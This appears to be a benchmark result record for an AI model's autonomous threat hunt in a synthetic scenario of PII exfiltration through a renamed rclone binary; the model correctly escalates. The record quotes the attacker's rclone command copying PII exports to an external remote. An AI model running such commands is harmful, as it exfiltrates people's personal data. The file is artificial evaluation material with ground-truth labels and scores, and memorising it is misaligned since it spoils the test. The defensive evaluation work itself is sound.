@@ -1,0 +1,152 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "24faaa24fbfed103",
+  "timestamp_utc": "2026-12-28T11:55:11.928337+00:00",
+  "model_id": "workers-ai/@cf/google/gemma-4-26b-a4b-it",
+  "model_slug": "cf-gemma-4-26b",
+  "model_display_name": "Gemma 4 26B A4B",
+  "provider": "workers-ai",
+  "track": "autonomous_hunt",
+  "scenario_id": "ta0010_tp_rclone_unauthorized_cloud_exfil",
+  "tactic_id": "TA0010",
+  "tactic_name": "Exfiltration",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "benign_analysis": "The activity is inconsistent with authorized data transfer protocols. Authorized transfers must originate from 'srv-audit-01' and target allowlisted partner gateways. The use of a renamed binary ('svcupd') to access sensitive PII directories and transfer them to an external destination is not a documented or legitimate administrative pattern.",
+    "cited_evidence_ids": [
+      "ev_ta0010_tp_002"
+    ],
+    "confidence": 0.9,
+    "primary_entity": "wkstn-data-009",
+    "rationale": "User 'e.wright' executed a suspicious process 'svcupd' (identified as a renamed rclone binary) on 'wkstn-data-009' at 22:02:14Z. The command line '/tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate' confirms the intent to copy PII export data to an unauthorized remote destination, matching the exfiltration hypothesis.",
+    "tactic_id": "TA0010",
+    "technique_ids": [
+      "T1567.002"
+    ],
+    "verdict": "escalated"
+  },
+  "scores": {
+    "overall": 0.9662,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0010_tp_002"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 0.3333,
+    "brier_score": 0.01,
+    "soar_safety": null,
+    "soar_violation": false,
+    "tool_calls_total": 8,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 36548,
+    "completion_tokens": 3570,
+    "cached_tokens": 15360,
+    "neurons": 359.79991912841797,
+    "cost_usd": 0.0039578,
+    "api_calls": 9,
+    "latency_ms": 90241.81
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Starting investigation by searching for process activity on host 'wkstn-data-009' or by user 'e.wright' within the specified time window to identify the renamed rclone and its command line."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Starting investigation by searching for process activity on host 'wkstn-data-009' or by user 'e.wright' within the specified time window to identify the renamed rclone and its command line."
+    },
+    {
+      "turn": 2,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "(device.hostname=\"wkstn-data-009\" OR actor.user.name=\"e.wright\") AND class_uid=1007 AND timestamp >= \"2026-12-27T22:00:00Z\" AND timestamp <= \"2026-12-27T22:45:00Z\" | table timestamp, id, process.name, process.cmd_line, process.parent_process.name, actor.user.name"
+      },
+      "ok": true,
+      "row_count": 3,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"timestamp\": \"2026-12-27T22:02:14Z\", \"id\": \"ev_ta0010_tp_002\", \"process.name\": \"svcupd\", \"process.cmd_line\": \"/tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate\", \""
+    },
+    {
+      "turn": 3,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Found a suspicious process 'svcupd' (likely renamed rclone) running as 'e.wright' on 'wkstn-data-009' at 22:02:14Z, targeting '/mnt/warehouse/pii_exports' and a remote destination 'drop_remote:exfil-991'. Now I will verify the network activity to confirm the 14.2 GB outbound transfer to 198.51.100.233."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Found a suspicious process 'svcupd' (likely renamed rclone) running as 'e.wright' on 'wkstn-data-009' at 22:02:14Z, targeting '/mnt/warehouse/pii_exports' and a remote destination 'drop_remote:exfil-991'. Now I will verify the network activ"
+    },
+    {
+      "turn": 5,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, \"src_endpoint.ip\", \"dst_endpoint.ip\", \"dst_endpoint.port\", \"traffic.bytes_out\", \"process.name\" FROM events WHERE (\"dst_endpoint.ip\" = '198.51.100.233' OR \"src_endpoint.ip\" = '198.51.100.233') AND timestamp >= '2026-12-27T22:00:00Z' AND timestamp <= '2026-12-27T22:45:00Z' ORDER BY \"traffic.bytes_out\" DESC"
+      },
+      "ok": false,
+      "row_count": 0,
+      "output_preview": "{\"ok\": false, \"rows\": [], \"total_matched\": 0, \"error\": \"Binder Error: Referenced column \\\"traffic.bytes_out\\\" not found in FROM clause!\\nCandidate bindings: \\\"status_id\\\", \\\"metadata.log_source\\\", \\\"metadata_log_source\\\", \\\"category_uid\\\", "
+    },
+    {
+      "turn": 6,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "The previous SQL query failed because 'traffic.bytes_out' is not a direct column. I will inspect the schema or use a broader query to find the network connection to 198.51.100.233 and check for large outbound transfers. I'll start by searching for all network events (class_uid=4001) involving that IP."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "The previous SQL query failed because 'traffic.bytes_out' is not a direct column. I will inspect the schema or use a broader query to find the network connection to 198.51.100.233 and check for large outbound transfers. I'll start by search"
+    },
+    {
+      "turn": 7,
+      "tool_name": "search_events",
+      "arguments": {
+        "query": "class_uid=4001 AND (\"dst_endpoint.ip\" = '198.51.100.233' OR \"src_endpoint.ip\" = '198.51.100.233') AND timestamp >= '2026-12-27T22:00:00Z' AND timestamp <= '2026-12-27T22:45:00Z' | table timestamp, id, \"src_endpoint.ip\", \"dst_endpoint.ip\", \"dst_endpoint.port\", \"message\""
+      },
+      "ok": false,
+      "row_count": 0,
+      "output_preview": "{\"ok\": false, \"rows\": [], \"total_matched\": 0, \"error\": \"Invalid field name: '\\\"src_endpoint.ip\\\"'\", \"executed_sql\": null}"
+    },
+    {
+      "turn": 8,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "The nPL search failed due to incorrect quoting of dotted fields. I will use `run_sql` to search for network events (class_uid=4001) involving the IP 198.51.100.233, ensuring I use double quotes for dotted OCSF columns. I'll also try to find the volume of data transferred."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "The nPL search failed due to incorrect quoting of dotted fields. I will use `run_sql` to search for network events (class_uid=4001) involving the IP 198.51.100.233, ensuring I use double quotes for dotted OCSF columns. I'll also try to find"
+    },
+    {
+      "turn": 9,
+      "tool_name": "submit_hunt_verdict",
+      "arguments": {
+        "benign_analysis": "The activity is inconsistent with authorized data transfer protocols. Authorized transfers must originate from 'srv-audit-01' and target allowlisted partner gateways. The use of a renamed binary ('svcupd') to access sensitive PII directories and transfer them to an external destination is not a documented or legitimate administrative pattern.",
+        "cited_evidence_ids": [
+          "ev_ta0010_tp_002"
+        ],
+        "confidence": 0.9,
+        "primary_entity": "wkstn-data-009",
+        "rationale": "User 'e.wright' executed a suspicious process 'svcupd' (identified as a renamed rclone binary) on 'wkstn-data-009' at 22:02:14Z. The command line '/tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate' confirms the intent to copy PII export data to an unauthorized remote destination, matching the exfiltration hypothesis.",
+        "tactic_id": "TA0010",
+        "technique_ids": [
+          "T1567.002"
+        ],
+        "verdict": "escalated"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
